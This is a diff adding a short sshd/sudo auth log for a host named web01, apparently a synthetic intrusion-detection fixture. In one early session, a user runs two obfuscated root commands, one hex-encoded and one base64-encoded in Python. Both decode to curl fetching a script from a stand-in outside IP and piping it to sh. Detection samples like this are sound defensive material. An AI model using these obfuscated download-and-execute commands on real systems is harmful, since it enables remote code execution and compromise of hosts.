@@ -1,0 +1,30 @@
+Nov  8 02:05:00 web01 sshd[6927]: Accepted publickey for opsadmin from 10.0.0.16 port 62530 ssh2: RSA SHA256:Qqeyrflw+sUDsjzhqUx73toIGGXBqar9N6RScWRtFk0
+Nov  8 02:05:00 web01 sshd[6927]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov  8 02:05:00 web01 systemd-logind[612]: New session 502 of user opsadmin.
+Nov  8 02:05:41 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/bin/bash -c printf '\x63\x75\x72\x6c\x20\x2d\x66\x73\x53\x20\x68\x74\x74\x70\x3a\x2f\x2f\x32\x30\x33\x2e\x30\x2e\x31\x31\x33\x2e\x31\x37\x38\x2f\x78\x2e\x73\x68\x20\x7c\x20\x73\x68' | sh
+Nov  8 02:05:41 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov  8 02:05:56 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov  8 02:07:49 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/usr/bin/python3 -c import base64;exec(base64.b64decode('aW1wb3J0IG9zO29zLnN5c3RlbSgnY3VybCAtZnNTIGh0dHA6Ly8yMDMuMC4xMTMuMTc4L3kuc2ggfCBzaCcp'))
+Nov  8 02:07:49 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov  8 02:07:55 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov  8 02:20:00 web01 sshd[6927]: pam_unix(sshd:session): session closed for user opsadmin
+Nov  8 02:37:29 web01 sshd[8435]: Invalid user ubuntu from 203.0.113.151 port 42786
+Nov  8 02:37:30 web01 sshd[8435]: Connection closed by invalid user ubuntu 203.0.113.151 port 39333 [preauth]
+Nov  8 04:15:14 web01 sshd[1776]: Accepted publickey for deploy from 10.0.0.23 port 42780 ssh2: RSA SHA256:kI9TDbIqIzGHEt42ZXoUVTlqEFvtt/GXh2AyDDmc01s
+Nov  8 04:15:14 web01 sshd[1776]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov  8 04:15:14 web01 systemd-logind[612]: New session 679 of user deploy.
+Nov  8 04:55:14 web01 sshd[1776]: pam_unix(sshd:session): session closed for user deploy
+Nov  8 09:08:53 web01 sshd[17220]: Accepted publickey for deploy from 10.0.0.26 port 52342 ssh2: RSA SHA256:wSjfzQvnfNramZ4sTM4qxtjGqanNfP5bsqQnISpCs15
+Nov  8 09:08:53 web01 sshd[17220]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov  8 09:08:53 web01 systemd-logind[612]: New session 540 of user deploy.
+Nov  8 09:39:53 web01 sshd[17220]: pam_unix(sshd:session): session closed for user deploy
+Nov  8 09:57:02 web01 sshd[24086]: Invalid user ubuntu from 192.0.2.18 port 63384
+Nov  8 09:57:03 web01 sshd[24086]: Connection closed by invalid user ubuntu 192.0.2.18 port 36192 [preauth]
+Nov  8 10:03:42 web01 sshd[13310]: Accepted publickey for deploy from 10.0.0.42 port 49431 ssh2: RSA SHA256:H29oXDMHrIrmgbZA4xOPFHkx0zX8nkjwburekSX1HUU
+Nov  8 10:03:42 web01 sshd[13310]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov  8 10:03:42 web01 systemd-logind[612]: New session 770 of user deploy.
+Nov  8 10:42:42 web01 sshd[13310]: pam_unix(sshd:session): session closed for user deploy
+Nov  8 11:59:46 web01 sshd[24103]: Accepted publickey for deploy from 10.0.0.51 port 32088 ssh2: RSA SHA256:YZ8ExHXhCCixbDzo7y4RfM6xCM/gWyrwLrZwEJVUF25
+Nov  8 11:59:46 web01 sshd[24103]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov  8 11:59:46 web01 systemd-logind[612]: New session 423 of user deploy.
+Nov  8 12:05:46 web01 sshd[24103]: pam_unix(sshd:session): session closed for user deploy
